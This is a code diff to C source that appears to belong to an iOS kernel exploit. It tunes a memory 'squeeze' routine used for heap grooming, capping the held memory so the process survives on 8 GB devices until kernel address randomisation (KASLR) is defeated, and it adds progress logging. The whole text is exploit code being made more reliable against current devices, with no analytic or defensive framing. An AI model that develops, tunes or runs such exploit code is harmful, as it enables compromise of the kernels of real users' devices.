@@ -485,6 +485,11 @@ static double kstack_park(int n)
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
+/* iOS 27 on 8 GB devices can report os_proc_available_memory() close to
+ * total RAM, which makes this loop try to hold ~6 GB (384 MB margin) and get
+ * jetsammed before KASLR resolves. Cap the incompressible hold and keep the
+ * headroom guard too. */
+#define SQ_MAX_HOLD (2048ull << 20)
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
@@ -536,13 +541,19 @@ static size_t squeeze(void)
 	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
-	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
+	while (sq_n < sq_cap &&
+	       (size_t)sq_n * (SQ_CHUNK >> 20) < (SQ_MAX_HOLD >> 20) &&
+	       os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
 			break;
 		sq_fill(p, x ^ (uint64_t)sq_n << 32);
 		sq[sq_n++] = p;
+		if ((sq_n % 32) == 0)
+			printf("[*] squeeze: %zu MB held, %zu MB headroom\n",
+			       (size_t)sq_n * (SQ_CHUNK >> 20),
+			       os_proc_available_memory() >> 20);
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
@@ -562,7 +573,8 @@ static void squeeze_hold(void)
 		munmap(sq[--sq_n], SQ_CHUNK);
 		sq[sq_n] = NULL;
 		pthread_mutex_unlock(&sq_lock);
-	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap) {
+	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap &&
+	           (size_t)sq_n * (SQ_CHUNK >> 20) < (SQ_MAX_HOLD >> 20)) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p != MAP_FAILED) {
